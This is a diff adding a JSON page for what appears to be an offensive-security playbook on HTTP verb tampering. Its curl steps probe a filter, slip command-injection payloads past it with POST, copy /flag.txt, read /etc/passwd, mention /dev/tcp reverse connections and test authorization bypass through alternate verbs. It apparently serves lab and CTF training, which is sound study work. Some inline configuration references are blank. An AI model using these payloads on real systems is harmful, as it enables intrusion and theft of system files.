@@ -1,0 +1,376 @@
+{
+ "slug": "verb-tampering",
+ "title": "Security Filters & HTTP Verb Tampering",
+ "navTitle": "",
+ "icon": "🚦",
+ "sector": "web",
+ "group": "web",
+ "groupLabel": "Web Attacks",
+ "kind": "web",
+ "order": 100,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "bypass"
+ ],
+ "description": "a security filter is only as strong as the request path it inspects. When an application validates one HTTP method but executes through a method-agnostic superglobal, switching verbs moves the payload around the filter without changing the sink. The same asymmetry breaks method-scoped authorization, which is why verb tampering is both an injection bypass and an authentication bypass.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "verb-tampering-detect-the-filter",
+   "title": "Detect the filter",
+   "rawTitle": "Detect the filter",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "verb-tampering-01",
+     "n": "01",
+     "title": "Establish the baseline and read the denial",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS -i \"http://<TARGET_IP>/index.php?filename=test.txt\"\ncurl -sS -i \"http://<TARGET_IP>/index.php?filename=test%3B\" | grep -Ei \"denied|malicious|invalid|HTTP/\"\ncurl -sS -i \"http://<TARGET_IP>/index.php?filename=test%7C\" | grep -Ei \"denied|malicious|invalid|HTTP/\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a normal response for the benign value, then a stable refusal string such as `Malicious Request Denied!` for the metacharacters, usually with HTTP 200 because the application renders the error itself.",
+      "decision": "metacharacters are filtered → Step 02. They execute already → go straight to the injection page for the matching class (Command Injection, SQL Injection).",
+      "next": "Step 02.",
+      "mistake": "treating a 200 as success. A filter rejection served by PHP still returns 200; read the body, not just the status.",
+      "evidence": "the benign response, the exact denial string, and the characters that triggered it."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bypass",
+     "tags": [
+      "bypass"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "verb-tampering-02",
+     "n": "02",
+     "title": "Map which verbs reach the handler",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "for verb in GET POST PUT DELETE HEAD OPTIONS TRACE; do\n  printf '%-7s ' \"$verb\"\n  curl -s -o /dev/null -w '%{http_code}\\n' -X \"$verb\" \"http://<TARGET_IP>/index.php\"\ndone\ncurl -sS -i -X OPTIONS \"http://<TARGET_IP>/index.php\" | grep -i allow"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "which verbs return `200`/`405`/`403`, and an `Allow:` header on `OPTIONS`. Verbs that reach the same page are candidate bypass paths.",
+      "decision": "`POST` or `PUT` is accepted → Step 03. Every verb is enforced uniformly → try payload-level encoding instead, or a different parameter.",
+      "next": "Step 03.",
+      "mistake": "assuming `405` means the verb is unusable. Some front ends block it while the backend framework behind a proxy still routes it.",
+      "evidence": "the verb/status table and the `Allow` header."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bypass",
+     "tags": [
+      "bypass"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "verb-tampering-bypass-the-filter",
+   "title": "Bypass the filter",
+   "rawTitle": "Bypass the filter",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "verb-tampering-03",
+     "n": "03",
+     "title": "Find the parameter-scope mismatch",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS \"http://<TARGET_IP>/index.php?filename=test%3B\" | grep -Ei \"denied|malicious\"\ncurl -sS -X POST -d \"filename=test%3B\" \"http://<TARGET_IP>/index.php\" | grep -Ei \"denied|malicious\"\ncurl -sS -X POST --data-urlencode \"filename=test;\" \"http://<TARGET_IP>/index.php\" | head -20"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the denial on `GET` but a different response on `POST` with the identical value. That difference is the filter boundary.",
+      "decision": "the `POST` value is not denied → Step 04. Both are denied → the filter covers both arrays; look for a parameter-name variant or encoding instead.",
+      "next": "Step 04.",
+      "mistake": "letting `curl -d` re-encode the payload. `--data-urlencode` sends exactly the characters you intend; quote and encode deliberately.",
+      "evidence": "the two requests side by side and the differing response."
+     },
+     "nextStep": "",
+     "notes": "Send the same parameter through each method and compare. A filter that reads `$_GET` while the sink reads `$_REQUEST` is the classic case: the value is checked in one array and executed from another.",
+     "tables": [],
+     "service": "bypass",
+     "tags": [
+      "bypass"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "verb-tampering-04",
+     "n": "04",
+     "title": "Confirm execution with a benign side-effect",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS -X POST -d \"filename=file1%3B+touch+file2%3B\" \"http://<TARGET_IP>/index.php\"\ncurl -sS \"http://<TARGET_IP>/index.php?filename=file1\" | grep -E \"file1|file2\"\ncurl -sS \"http://<TARGET_IP>/\" | grep -E \"file1|file2\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "the endpoint accepts commands or file paths. Use a harmless marker command first; do not start with a destructive payload.",
+      "lookFor": "the marker file appearing in a directory listing or the page output. That proves the separator survived and the shell ran.",
+      "decision": "the marker appears → Step 05. No marker but no denial → the sink may be blind; set up an out-of-band listener or a timestamp side-effect.",
+      "next": "Step 05.",
+      "mistake": "assuming `touch` output is visible. `touch` prints nothing; prove it through a listing or a follow-up `ls`.",
+      "evidence": "the request, the listing showing the marker, and the exact separator used."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bypass",
+     "tags": [
+      "bypass"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "verb-tampering-05",
+     "n": "05",
+     "title": "Escalate to a readable artifact",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS -X POST -d \"filename=file%3B+cp+/flag.txt+./\" \"http://<TARGET_IP>/index.php\"\ncurl -sS \"http://<TARGET_IP>/flag.txt\"\ncurl -sS -X POST -d \"filename=file%3B+cat+/etc/passwd\" \"http://<TARGET_IP>/index.php\" | head"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "confirmed command execution. Copying a file changes the target; remove it afterwards.",
+      "lookFor": "the copied file fetching over plain HTTP, or command output reflected into the response.",
+      "decision": "the file reads → capture it and move to local enumeration. Copy is blocked → use `cat` or write to `/dev/tcp` for a reverse connection.",
+      "next": "local enumeration.",
+      "mistake": "copying into a directory the web server cannot read, or one that blocks dotfiles. Use the document root shown by the app.",
+      "evidence": "the payload, the HTTP fetch of the artifact, and the cleanup command (`rm`)."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bypass",
+     "tags": [
+      "bypass"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "verb-tampering-06",
+     "n": "06",
+     "title": "Test method-scoped authorization",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "curl -sS -o /dev/null -w '%{http_code}\\n' \"http://<TARGET_IP>/admin/\"\ncurl -sS -o /dev/null -w '%{http_code}\\n' -X POST \"http://<TARGET_IP>/admin/\"\ncurl -sS -o /dev/null -w '%{http_code}\\n' -X HEAD \"http://<TARGET_IP>/admin/\"\ncurl -sS -i -X TRACE \"http://<TARGET_IP>/admin/\" | head -5"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "an authenticated area. This checks whether protection is attached to a verb instead of a route; it does not defeat the login itself.",
+      "lookFor": "`401`/`403` on `GET` but `200` or a redirect to the protected content on another verb. A `TRACE` echo is a separate finding.",
+      "decision": "another verb reaches the page → the auth rule uses `` or a verb-specific ``; document the bypass. All verbs return `401` → the rule is method-agnostic.",
+      "next": "report the configuration weakness; use the content you reached.",
+      "mistake": "calling a `200` an authorization bypass without proving it returns the protected body. A generic 200 error page is not access.",
+      "evidence": "the verb/status/body comparison and the configuration pattern inferred from it."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "bypass",
+     "tags": [
+      "bypass"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "verb-tampering-decision-tree",
+   "title": "Decision tree",
+   "rawTitle": "Decision tree",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Finding",
+      "Do this",
+      "Do not"
+     ],
+     "rows": [
+      [
+       "`GET` denied, `POST` accepted",
+       "Switch the verb (Step 03)",
+       "Re-send the same verb with more encoding"
+      ],
+      [
+       "Marker file appears",
+       "Escalate to artifact read (Step 05)",
+       "Start with a destructive command"
+      ],
+      [
+       "Sink is blind",
+       "Use OOB or timestamps",
+       "Assume failure from an empty response"
+      ],
+      [
+       "`401` on `GET` only",
+       "Test other verbs (Step 06)",
+       "Declare the admin area secure"
+      ],
+      [
+       "`TRACE` echoes input",
+       "Report it separately",
+       "Treat it as the same bug"
+      ],
+      [
+       "All verbs filtered",
+       "Try payload encoding or another parameter",
+       "Stop at the first denial"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "verb-tampering-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`POST` returns `405`",
+       "Server or proxy blocks the verb",
+       "Try `PUT`, or a verb the `Allow` header lists"
+      ],
+      [
+       "Payload arrives encoded",
+       "`curl -d` re-encoded it",
+       "Use `--data-urlencode` and pre-encode `%3B`"
+      ],
+      [
+       "No marker, no denial",
+       "Sink is blind",
+       "Use a listener, DNS callback, or timestamp"
+      ],
+      [
+       "Copied file returns `403`",
+       "Web server denies it",
+       "Copy to the app's own upload or cache directory"
+      ],
+      [
+       "`HEAD` shows `200`",
+       "Header-only response",
+       "Fetch the body with `GET` to confirm content"
+      ],
+      [
+       "Auth bypass seems to work",
+       "Generic 200 error page",
+       "Compare the body, not just the status"
+      ]
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "verb-tampering-evidence",
+   "title": "Evidence",
+   "rawTitle": "Evidence",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The benign request and the exact denial signature of the filter.",
+      "The verb/status matrix and the `Allow` header.",
+      "The paired requests that show the scope mismatch.",
+      "The marker command and the listing that proves execution.",
+      "The artifact read, the cleanup command, and any auth-bypass response body.",
+      "The inferred server configuration (``, ``, verb-scoped ``)."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "verb-tampering-references",
+   "title": "References",
+   "rawTitle": "References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "`curl --help`, `man curl`.",
+      "OWASP:",
+      "Apache `` / ``:",
+      "Tomcat security constraints:"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "verb-tampering-verification-note",
+   "title": "Verification note",
+   "rawTitle": "Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `curl`. No target was contacted, so every step is **Documented**. Whether a verb reaches the handler, and whether a filter covers every superglobal, is environment dependent; Steps 03–06 are **Advanced** and change or probe the target. Payload-level evasion for a specific injection class (encoding, comments, alternate separators) belongs on the Command Injection, SQL Injection and XSS pages rather than here."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 6,
+ "commandCount": 6
+}
